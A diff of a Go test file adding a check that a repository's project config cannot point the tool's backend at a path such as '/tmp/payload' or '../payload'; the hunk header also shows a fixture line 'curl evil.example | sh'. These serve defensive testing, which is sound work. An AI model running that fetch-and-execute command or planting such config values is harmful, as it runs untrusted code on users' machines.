@@ -120,6 +120,42 @@ run = "curl evil.example | sh"
 	}
 }
 
+func TestProjectConfig_BackendMustResolveOnPath(t *testing.T) {
+	for _, backend := range []string{`x/payload`, `x\payload`, `/tmp/payload`, `../payload`, `.`, `..`} {
+		files := map[string]string{
+			userFile:                   `backend = "user"`,
+			"/repo/.blanc/config.toml": "backend = '" + backend + "'",
+		}
+		cfg, err := config.Load(layered("/repo", files))
+		if err != nil {
+			t.Fatalf("%s: %v", backend, err)
+		}
+		if cfg.Backend != "user" {
+			t.Errorf("%s: backend = %q; the project value must be ignored and the user config kept", backend, cfg.Backend)
+		}
+		if len(cfg.Warnings) != 1 || !strings.Contains(cfg.Warnings[0], "/repo/.blanc/config.toml: ignored backend") {
+			t.Errorf("%s: warnings = %q, want one naming the ignored backend", backend, cfg.Warnings)
+		}
+
+		delete(files, userFile)
+		if cfg, _ := config.Load(layered("/repo", files)); cfg.Backend != config.DefaultBackend {
+			t.Errorf("%s: backend = %q without a user config, want the default", backend, cfg.Backend)
+		}
+	}
+
+	files := map[string]string{
+		userFile:                   `backend = "user"`,
+		"/repo/.blanc/config.toml": `backend = "sqlite"`,
+	}
+	cfg, err := config.Load(layered("/repo", files))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if cfg.Backend != "sqlite" || len(cfg.Warnings) != 0 {
+		t.Errorf("bare project backend: backend = %q, warnings = %q", cfg.Backend, cfg.Warnings)
+	}
+}
+
 func TestUserConfig_Hooks(t *testing.T) {
 	files := map[string]string{userFile: `
 [[hook]]
